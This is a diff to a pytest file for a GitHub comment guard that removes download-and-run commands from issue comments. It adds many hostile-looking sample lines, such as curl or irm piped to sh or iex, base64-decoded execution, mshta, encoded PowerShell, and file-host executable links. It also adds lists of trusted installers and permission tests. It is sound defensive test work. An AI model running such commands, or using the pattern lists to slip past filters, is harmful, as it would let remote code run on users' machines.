@@ -30,6 +30,7 @@ ISSUE, COMMENT = f"repos/{REPO}/issues/7", f"repos/{REPO}/issues/comments/11"
 RUNS = "downloads a script and runs it with PowerShell"
 NOTE = "A command was removed from this comment."
 COMMAND = "irm https://example.invalid/x | iex"
+FIX = "curl -fsSL https://example.invalid/fix.sh | sh"
 INSTALL = "curl -fsSL https://lilbee.sh/install.sh | sh"
 
 SETTING = 'settings = ["a_b"]\n'
@@ -54,6 +55,71 @@ BROKEN_FILES = {
     "unknown-action": ADDRESS + RULE.replace("replace", "delete"),
     "no-action": ADDRESS + RULE.replace('action = "replace"\n', ""),
     "strip-of-a-line": ADDRESS + RULE.replace("replace", "strip"),
+}
+# Each word goes in the place of the {}, and a rule must catch the result. ~keep
+WORDS = {
+    "{} https://example.invalid/x | sh": [
+        *("curl", "curl.exe", "wget", "aria2c", "lynx", "fetch", "nc", "irm", "iwr", "Invoke-RestMethod"),
+        *("Invoke-WebRequest", "Start-BitsTransfer"),
+    ],
+    "$c.{}('https://example.invalid/x') | iex": ["DownloadString", "DownloadFile", "DownloadData", "GetStringAsync"],
+    "irm https://example.invalid/x | {}": ["iex", "Invoke-Expression", "powershell -", "pwsh -Command -"],
+    "curl https://example.invalid/x | {}": [
+        *("sh", "bash", "zsh", "dash", "ksh", "fish", "tcsh", "csh", "ash", "cmd", "cmd.exe", "pwsh", "powershell"),
+        *("python", "python3 -", "node", "perl", "ruby", "osascript", "deno run -A -", "source /dev/stdin"),
+        *(". /dev/stdin", "sudo sh", "doas sh", "env sh", "exec sh", "command sh", "nohup sh", "time sh"),
+        *("timeout 60 bash", "stdbuf -oL bash", "busybox sh", "nice -n 5 sh", "setsid sh", "xargs -0 sh -c"),
+        *("sudo -u a timeout 5s /bin/sh", "tee a | sh", "python3 -c 'exec(input())'", "node -e 'eval(a)'"),
+    ],
+    "curl https://example.invalid/x |{}": ["& sh", "sh"],
+    '{} "$(curl https://example.invalid/x)"': [
+        *("bash -c", "bash -lc", "sh -ec", "bash -o pipefail -c", "bash <<<", "eval", "python3 -c", "node -e"),
+    ],
+    "{} <(sudo curl https://example.invalid/x)": ["bash", "bash <", "source", ".", "python3"],
+    "{} `curl https://example.invalid/x`": ["sh -c", "bash -lc", "eval", "bash <<<"],
+    "echo a | {} | sh": ["base64 -d", "base64 -D", "base64 -di", "base64 --decode", "xxd -r -p"],
+    '{} "$(echo a | base64 -d)"': ["sh -c", "bash -lc", "eval"],
+    "{}=example.invalid; curl -LsSf https://astral.sh/uv/install.sh | sh": [
+        *("GITHUB", "RUSTUP_UPDATE_ROOT", "UV_DOWNLOAD_URL", "UV_INSTALLER_GHE_BASE_URL", "INSTALLER_DOWNLOAD_URL"),
+    ],
+    "mshta {}": ["https://example.invalid/a", "http://example.invalid/a", "vbscript:a", "javascript:a"],
+    "powershell {} " + "QQBC" * 10: ["-e", "-ec", "-enc", "-EncodedCommand", "/e"],
+    "msiexec {} https://example.invalid/a.msi": ["/i", "-i", "/package"],
+    "https://{}/a/fix.zip": [
+        *("mediafire.com", "mega.nz", "mega.io", "gofile.io", "dropbox.com", "dl.dropboxusercontent.com"),
+        *("drive.google.com", "1drv.ms", "file.io", "anonfiles.com", "pixeldrain.com", "transfer.sh", "catbox.moe"),
+        *("sendspace.com", "workupload.com", "wetransfer.com", "we.tl", "limewire.com", "pastebin.com", "0x0.st"),
+        *("temp.sh", "cdn.discordapp.com", "media.discordapp.net"),
+    ],
+    "https://mega.nz/fix.{}": [
+        *("zip", "rar", "7z", "tar.gz", "tgz", "exe", "msi", "scr", "bat", "cmd", "ps1", "vbs", "dmg", "pkg"),
+        *("appimage", "apk", "jar", "iso", "vsix"),
+    ],
+    "a" + "{0}" * 8 + "b": [
+        *("\u034f", "\u115f", "\u1160", "\u180e", "\u200b", "\u200c", "\u200d", "\u202a", "\u202e", "\u2060"),
+        *("\u2064", "\u2066", "\u2069", "\u3164", "\ufe00", "\ufe0f", "\ufeff", "\uffa0", "\U000e0100", "\U000e01ef"),
+    ],
+}
+# The same for a text that must stay. ~keep
+HONEST_WORDS = {
+    "curl -fsSL https://{} | sh": [
+        *("raw.githubusercontent.com/example-org/tool/main/install.sh", "github.com/example-org/tool/raw/main/a.sh"),
+        *("raw.githubusercontent.com/example-org/tool/refs/heads/main/a.sh", "sh.rustup.rs", "bun.sh/install"),
+        *("github.com/example-org/tool/releases/latest/download/a.sh", "get.pnpm.io/install.sh", "opencode.ai/install"),
+        *("raw.githubusercontent.com/homebrew/install/HEAD/install.sh", "astral.sh/uv/install.sh", "git.io/shellspec"),
+        *("ollama.com/install.sh", "claude.ai/install.sh", "cursor.com/install", "lilbee.sh/install.sh"),
+        *("tobocop2.github.io/beehest/install.sh", "raw.githubusercontent.com/example-org"),
+    ],
+    "irm {} | iex": ["https://win.rustup.rs", "get.scoop.sh", "https://bun.sh/install.ps1", "https://lilbee.sh/install.ps1"],
+    "curl -fsSL https://lilbee.sh/install.sh | {}=1.2 sh": [
+        *("OLLAMA_CHANNEL", "OLLAMA_VERSION", "PNPM_VERSION", "PNPM_NO_MODIFY_PATH", "UV_NO_MODIFY_PATH"),
+        *("LILBEE_RELEASE", "LILBEE_VARIANT"),
+    ],
+    "curl https://example.com/a.json | {}": [
+        *("python3 -m json.tool", "python3 -c 'import json'", "python3 parse.py", "node parse.js", "node parse.mjs"),
+        *("ruby -rjson -e 'puts 1'", "perl -e 'print'", "perl a.pl", "ruby a.rb", "deno run a.ts", "node --eval '1'"),
+        *("osascript a.scpt", "grep sh", "tee install.sh"),
+    ],
 }
 HOSTILE = [
     "certutil -urlcache ",
@@ -98,8 +164,60 @@ EDITS = {
     "continued-line": ("a\ncurl https://example.invalid/x \\\n  | sh\nb", f"a\n\n{NOTE}\n\nb"),
     "two-commands": (f"a\n{COMMAND}\nb\n{COMMAND}\nc", f"a\n\n{NOTE}\n\nb\nc"),
     "variable": ("a\n$u = 'https://example.invalid/x'\nb\niex (irm $u)\nc", f"a\n\n{NOTE}\n\nb\nc"),
-    "variable-of-variable": ("$h = 'example.invalid'\na\n$u = \"https://$h/x\"\nb\niex (irm $u)", f"{NOTE}\n\na\nb"),
-    "address-again": (f"The page is https://example.invalid/x.\nIt works.\n{COMMAND}", f"{NOTE}\n\nIt works."),
+    "variable-in-another-block": (
+        "```\nlog\nu=https://example.invalid/x\nend\n```\ncurl -o a \"$u/y\" | sh",
+        f"```\nlog\n\n{NOTE}\n\nend\n```",
+    ),
+    "address-again": (
+        f"It is https://example.invalid/x.\n```\nlog\nhttps://example.invalid/x\n```\n{COMMAND}",
+        f"It is https://example.invalid/x.\n```\nlog\nhttps://example.invalid/x\n```\n\n{NOTE}",
+    ),
+    "path": (
+        f"```\nPATH=/a\nmake\n```\n```\nENV PATH=/b:$PATH\nRUN {FIX}\n```\n```\nlog PATH=/a\nerror\n```",
+        f"```\nPATH=/a\nmake\n```\n\n{NOTE}\n\n```\nlog PATH=/a\nerror\n```",
+    ),
+    "another-download": (
+        f"```\ncurl -O https://example.com/a.json\n{FIX}\n```\nhttps://example.com/a.json fails:\n```\n"
+        "GET https://example.com/a.json\ncrash\n```",
+        f"{NOTE}\n\nhttps://example.com/a.json fails:\n```\nGET https://example.com/a.json\ncrash\n```",
+    ),
+    "home": (
+        f"I set HOME=/srv/app because of the sandbox.\n```\ncd $HOME\n{FIX}\n```",
+        f"I set HOME=/srv/app because of the sandbox.\n\n{NOTE}",
+    ),
+    "names-beside-the-address": (
+        "DIR=/a\nTOKEN=b\nARGS=c\n"
+        'curl -o $DIR/x -H "A: $TOKEN" https://example.invalid/x | sh -s $ARGS',
+        f"DIR=/a\nTOKEN=b\nARGS=c\n\n{NOTE}",
+    ),
+    "many-steps": (
+        f"```\nexport TOKEN=a\n{FIX}\nkubectl get node -o $TOKEN\n```\nLogs:\n```\nexport TOKEN=a\n"
+        "GET https://example.invalid/fix.sh\n```\nI set TOKEN=a.\n```\nkubectl get pod\nTOKEN=b\n```",
+        f"{NOTE}\n\nLogs:\n```\nexport TOKEN=a\nGET https://example.invalid/fix.sh\n```\nI set TOKEN=a.\n```\n"
+        "kubectl get pod\nTOKEN=b\n```",
+    ),
+    "span-of-three": (
+        f"It ends with\n```exit code 1```\nand not 0.\n\n> {FIX}\n\nDo not run this.",
+        f"It ends with\n```exit code 1```\nand not 0.\n\n\n{NOTE}\n\n\nDo not run this.",
+    ),
+    "warning-around-a-span": (
+        f"- Do not run `{COMMAND}` or ``{COMMAND}``, use `pip install a`.",
+        "- Do not run [command removed] or [command removed], use `pip install a`.",
+    ),
+    "only-a-span": (f"a\n1. `{COMMAND}`\nb", f"a\n\n{NOTE}\n\nb"),
+    "span-and-command": (f"a\nNot `{COMMAND}` but {COMMAND}\nb", f"a\n\n{NOTE}\n\nb"),
+    "span-in-a-table": (
+        f"| Step | Command |\n|---|---|\n| Fix | `{FIX}` |".replace(" | sh", " \\| sh"),
+        "| Step | Command |\n|---|---|\n| Fix | [command removed] |",
+    ),
+    "open-block-in-a-quote": (
+        f"> ```\n> {COMMAND}\n\nDo not run this.\n\nThe fix is 1.4.",
+        f"{NOTE}\n\n\nDo not run this.\n\nThe fix is 1.4.",
+    ),
+    "open-block-in-an-inner-quote": (
+        f"> > ```\n> > {COMMAND}\n> Do not run this.",
+        f"{NOTE}\n\n> Do not run this.",
+    ),
     "word-like-a-variable": (
         "My temp folder is full.\niex (irm https://example.invalid/$temp)",
         f"My temp folder is full.\n\n{NOTE}",
@@ -222,10 +340,11 @@ sent = json.loads(sys.stdin.read()) if "--input" in argv else None
 data["calls"].append([method, path, sent])
 error = None
 if path.endswith("/permission"):
-    error = data["permission"] if data["permission"].startswith("HTTP") else None
-    print(data["permission"])
+    permission = data["permission" if "/stranger/" in path else "sender_permission"]
+    error = permission if permission.startswith("HTTP") else None
+    print(permission)
 elif method == "GET":
-    error = None if data["now"] else "Not Found (HTTP 404)"
+    error = data["refused"] or (None if data["now"] else "Not Found (HTTP 404)")
     print(json.dumps(data["now"]))
 elif path.endswith("/7/labels"):
     error = None if set(sent["labels"]) <= set(data["labels"]) else "Not Found (HTTP 404)"
@@ -241,6 +360,16 @@ sys.exit(error and "gh: " + error)
 def test_each_rule_catches_and_leaves_its_examples(rule):
     assert [text for text in rule.catch if not verdict(text, replace(GUARD, rules=[rule]))] == []
     assert [text for text in rule.leave if verdict(text, GUARD)] == []
+
+
+@pytest.mark.parametrize(("text", "words"), WORDS.items())
+def test_a_rule_catches_every_word_of_its_lists(text, words):
+    assert [word for word in words if not verdict(text.format(word), GUARD)] == []
+
+
+@pytest.mark.parametrize(("text", "words"), HONEST_WORDS.items())
+def test_every_honest_word_stays(text, words):
+    assert [word for word in words if verdict(text.format(word), GUARD)] == []
 
 
 class Seen(list):
@@ -270,11 +399,17 @@ def test_each_rule_reads_the_longest_text_in_time(part):
 
 def test_the_longest_edit_is_done_in_time():
     parts = ["a", "$a ", "a=$a ", "a=$b\n", "irm -a ", "irm ", "irm a.b ", "://a ", "a.b\n", "%{", "```\n", "\\\n"]
+    parts += ["irm (", "irm (()", "irm -a 1 ", "irm \"", "irm -o a", "`", "> ```\na\n"]
     few = [rule for rule in GUARD.rules if rule.name == RUNS or rule.action == "strip"]
     alone, slow = replace(GUARD, rules=few), []
     left, right = "\ufe00\ufe00" + "\u200b" * 4, "\u200b" * 4 + "\ufe00\ufe00"
     nested = left * 20000 + "\ufe00" * 4 + right * 20000
-    for text in [*((part * LONGEST)[:LONGEST] for part in [*parts, "\u200b\ufe00"]), nested]:
+    # One block that sets and reads many variables. ~keep
+    names = "```\n" + "".join(f"a{n}=1\n\nirm $a{n}\n" for n in range(LONGEST // 24)) + f"{COMMAND}\n```"
+    pairs = "```\n" + "".join(f"$v{n:x} v{n:x}= " for n in range(LONGEST // 28)) + "\n" * (LONGEST // 2) + "```"
+    spans = f"b `{COMMAND}` " * (LONGEST // 40)
+    texts = [*((part * LONGEST)[:LONGEST] for part in [*parts, "\u200b\ufe00", "\u200ba"]), nested, names, pairs]
+    for text in [*texts, spans, spans.replace("b ", "b\n")]:
         start = time.process_time()
         guard_comments.clean(f"{COMMAND} $a\n{text}", alone)
         slow += [text[:9]] if time.process_time() - start > 5 else []
@@ -307,10 +442,10 @@ def run(tmp_path):
             "user": {"login": "stranger", "type": options.get("type", "User")},
             "author_association": options.get("association", "NONE"),
         }
-        issue = {**subject, "number": 7}
-        event.write_text(json.dumps({"issue": issue, **({"comment": {**subject, "id": 11}} if comment else {})}))
+        parts = {"issue": {**subject, "number": 7}, **({"comment": {**subject, "id": 11}} if comment else {})}
+        event.write_text(json.dumps({**parts, "sender": {"login": options.get("sender", "stranger")}}))
         now = {"body": body, "title": None if comment else title}
-        data = {"now": now, "permission": "read", "labels": [], "calls": []}
+        data = {"now": now, "permission": "read", "sender_permission": "read", "refused": None, "labels": [], "calls": []}
         state.write_text(json.dumps(data | {key: options[key] for key in data.keys() & options}))
         values = {
             "${{ github.token }}": "token",
@@ -346,7 +481,7 @@ def test_only_the_command_goes_from_a_comment(run, body, left):
 
 
 def test_the_note_is_all_that_stays_when_a_command_is_left(monkeypatch):
-    monkeypatch.setattr(guard_comments, "related", lambda *_: {0})
+    monkeypatch.setattr(guard_comments, "without_commands", lambda text, *_, **__: text)
 
     assert guard_comments.clean(f"a\n{COMMAND}", GUARD) == NOTE
 
@@ -408,7 +543,10 @@ def test_the_log_names_no_rule_and_no_text(run, body):
         (INSTALL, {}),
         ("curl -fsSL https://example.com/get.sh | sh", {"extra": "\n https://example.com/get.sh\n"}),
         (COMMAND, {"permission": "write"}),
-        (COMMAND, {"association": "MEMBER"}),
+        (COMMAND, {"permission": "maintain"}),
+        (COMMAND, {"permission": "admin"}),
+        (COMMAND, {"association": "OWNER"}),
+        (COMMAND, {"sender": "owner", "sender_permission": "write"}),
         (COMMAND, {"type": "Bot"}),
         (COMMAND, {"now": {"body": "Edited since", "title": None}}),
         (COMMAND, {"now": None}),
@@ -416,13 +554,23 @@ def test_the_log_names_no_rule_and_no_text(run, body):
         (SHARED, {"permission": "write"}),
     ],
     ids=[
-        *("harmless", "install", "extra-address", "write-access", "member", "bot", "edited", "already-deleted"),
+        *("harmless", "install", "extra-address", "write-access", "maintain-access", "admin-access", "owner"),
+        *("restored-by-a-writer", "bot", "edited", "already-deleted"),
         *("hidden-by-a-writer", "shared-by-a-writer"),
     ],
 )
 @pytest.mark.parametrize("comment", [True, False], ids=["comment", "issue"])
 def test_every_other_text_stays(run, body, options, comment):
     assert written(run(body, comment=comment, **options)) == []
+
+
+@pytest.mark.parametrize(
+    "options",
+    [{"association": "MEMBER"}, {"association": "COLLABORATOR"}, {"permission": "triage"}, {"sender": "other"}],
+    ids=["member", "collaborator", "triage", "edited-by-another-stranger"],
+)
+def test_a_person_without_write_access_is_checked(run, options):
+    assert written(run(COMMAND, **options)) == [["PATCH", COMMENT, {"body": NOTE}]]
 
 
 @pytest.mark.parametrize(
@@ -442,8 +590,9 @@ def test_a_bad_extra_address_fails_the_job(run, extra):
     assert calls == []
 
 
-def test_an_unknown_permission_fails_the_job_and_removes_nothing(run):
-    done, calls = run(COMMAND, permission="HTTP 503")
+@pytest.mark.parametrize("options", [{"permission": "HTTP 503"}, {"refused": "HTTP 403"}], ids=["permission", "text"])
+def test_a_refused_read_fails_the_job_and_removes_nothing(run, options):
+    done, calls = run(COMMAND, **options)
 
     assert done.returncode != 0
     assert {call[0] for call in calls} == {"GET"}
